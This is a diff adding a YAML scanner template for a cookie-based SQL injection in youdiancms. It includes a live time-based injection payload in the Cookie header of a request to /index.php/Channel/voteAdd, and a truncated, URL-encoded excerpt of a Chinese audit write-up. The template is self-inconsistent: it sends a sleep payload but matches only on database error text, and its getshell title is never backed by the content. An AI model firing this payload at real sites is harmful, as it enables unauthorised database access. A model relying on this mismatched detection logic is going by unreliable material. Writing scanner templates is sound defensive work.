@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-6325'
+Name: '代码审计之 youdiancms 最新版 getshell 漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php/Channel/voteAdd'
+    Headers: |-
+      Accept: application/json, text/javascript, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+      Cookie: youdianfu[0]=exp;youdianfu[1]==(select 1 from(select sleep(3))a)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】代码审计之 youdiancms 最新版 getshell 漏洞
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/H6G87ezaQqCrRmi6SfWZ5Q"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cstrong%3E本文首发于****奇安信攻防社区%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E社区有奖征稿%3C/strong%3E%3C/p%3E
+  %3Cp%3E· 基础稿费、额外激励、推荐作者、连载均有奖励，年度投稿 top3 还有神秘大奖！%3C/p%3E
+  %3Cp%3E· 将稿件提交至奇安信攻防社区（点击底部 阅读原文 ，加入社区）%3C/p%3E
+  %3Cp%3E%3Ca href="https://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247489051&idx=1&sn=0f4d1ba03debd5bbe4d7da69bc78f4f8&scene=21#wechat_redirect"%3E点击链接了解征稿详情%3C/a%3E%3C/p%3E
+  %3Ch2%3E%3Cstrong%3E前言%3C/strong%3E%3C/h2%3E
+  %3Cp%3E在近期的授权项目中，遇到了一个目标，使用了 youdiancms，需要获取权限，进而进行审计，本次代码审计过程先发现 SQL 注入漏洞，继续审计发现 getshell 的漏洞，本文将本次审计过程书写下来, 仅作为学习研究，请勿用作非法用途。%3C/p%3E
+  %3Ch2%3E%3Cstrong%3E0x01 未授权 SQL 注入%3C/strong%3E%3C/h2%3E
+  %3Cp%3E首先拿到源码一看，发现该系统是基于 THINKPHP3 开发的。%3C/p%3E
+  %3Cp%3E在App/Lib/Action/HomeBaseAction.class.php:16%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719689503679540.png" alt="image"%3E%3C/p%3E
+  %3Cp%3Ecookie 可控，然后赋值给了$this->_fromUser%3C/p%3E
+  %3Cp%3E跟踪一下$this->_fromUser的引用。%3C/p%3E
+  %3Cp%3E在App/Lib/Action/Home/ChannelAction.class.php:732%3C/p%3E
+  %
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-12525）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112525
+  https://mp.weixin.qq.com/s/H6G87ezaQqCrRmi6SfWZ5Q
+  https://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247489051&idx=1&sn=0f4d1ba03debd5bbe4d7da69bc78f4f8&scene=21#wechat_redirect
+  http://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247489568&idx=1&sn=56beddb5ef58d9556d75bbd8dd146dd2&chksm=eafa506cdd8dd97a9420b312770c8ea1bdeb0394ce38ef54834e60e91c0b404f934ac494ca3c&scene=21#wechat_redirect
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 代码审计之 youdiancms 最新版 getshell 漏洞
+    Description: |
+      【语料描述】代码审计之 youdiancms 最新版 getshell 漏洞
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/H6G87ezaQqCrRmi6SfWZ5Q"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cstrong%3E本文首发于****奇安信攻防社区%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E社区有奖征稿%3C/strong%3E%3C/p%3E
+      %3Cp%3E· 基础稿费、额外激励、推荐作者、连载均有奖励，年度投稿 top3 还有神秘大奖！%3C/p%3E
+      %3Cp%3E· 将稿件提交至奇安信攻防社区（点击底部 阅读原文 ，加入社区）%3C/p%3E
+      %3Cp%3E%3Ca href="https://mp.weixin.qq.com/s?__biz=MzI2NzY5MDI3NQ==&mid=2247489051&idx=1&sn=0f4d1ba03debd5bbe4d7da69bc78f4f8&scene=21#wechat_redirect"%3E点击链接了解征稿详情%3C/a%3E%3C/p%3E
+      %3Ch2%3E%3Cstrong%3E前言%3C/strong%3E%3C/h2%3E
+      %3Cp%3E在近期的授权项目中，遇到了一个目标，使用了 youdiancms，需要获取权限，进而进行审计，本次代码审计过程先发现 SQL 注入漏洞，继续审计发现 getshell 的漏洞，本文将本次审计过程书写下来, 仅作为学习研究，请勿用作非法用途。%3C/p%3E
+      %3Ch2%3E%3Cstrong%3E0x01 未授权 SQL 注入%3C/strong%3E%3C/h2%3E
+      %3Cp%3E首先拿到源码一看，发现该系统是基于 THINKPHP3 开发的。%3C/p%3E
+      %3Cp%3E在App/Lib/Action/HomeBaseAction.class.php:16%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719689503679540.png" alt="image"%3E%3C/p%3E
+      %3Cp%3Ecookie 可控，然后赋值给了$this->_fromUser%3C/p%3E
+      %3Cp%3E跟踪一下$this->_fromUser的引用。%3C/p%3E
+      %3Cp%3E在App/Lib/Action/Home/ChannelAction.class.php:732%3C/p%3E
+      %
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-12525）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-12525)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-12525). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
